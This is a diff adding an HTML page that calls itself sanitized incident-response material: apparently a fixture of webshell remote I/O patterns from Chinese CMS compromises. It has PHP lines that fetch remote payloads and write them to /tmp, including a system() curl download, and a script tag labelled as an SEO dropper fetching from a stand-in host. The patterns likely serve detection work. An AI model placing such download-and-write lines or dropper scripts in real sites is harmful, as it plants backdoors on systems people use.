@@ -1,0 +1,39 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="utf-8">
+  <title>Sanitized IR: Discuz / Dede / PHPCMS / Empire webshell remote I/O stack</title>
+  <!-- discuz uc_server source/plugin forum.php leftover markers -->
+  <!-- dedecms dede/ templets/default data/common.inc -->
+  <!-- phpcms caches/caches_ empirecms e/class -->
+</head>
+<body>
+<pre>
+<?php
+// Discuz-style remote helpers (sanitized absolute URLs only)
+dfsockopen("https://dz-dfsock.bad.example/d");
+uc_fopen("https://dz-ucfopen.bad.example/u");
+loadscript("https://dz-loadscript.bad.example/s.js");
+dajaxframe("https://dz-dajax.bad.example/a");
+// DedeCMS remote image/http down
+DownImageKeep("https://dede-downimg.bad.example/i.jpg");
+HttpDown("https://dede-httpdown.bad.example/h");
+// PHPCMS / Empire style
+string2ES("https://phpcms-es.bad.example/e");
+eapi_url("https://empire-eapi.bad.example/api");
+// Generic webshell remote I/O still common on CN CMS dumps
+file_put_contents("/tmp/x", file_get_contents("https://ws-fput-fget.bad.example/p"));
+call_user_func("file_get_contents", "https://ws-calluser.bad.example/c");
+system("curl https://ws-syscurl.bad.example/x -o /tmp/a");
+curl_setopt($ch, CURLOPT_URL, "https://ws-curlopt.bad.example/o");
+wp_remote_get("https://ws-wprg.bad.example/g");
+->setRequestUrl("https://typecho-req.bad.example/t");
+?>
+</pre>
+<script>
+// SEO dropper next to CN CMS compromise
+fetch("https://cncms-fetch.bad.example/f");
+</script>
+</body>
+</html>
+
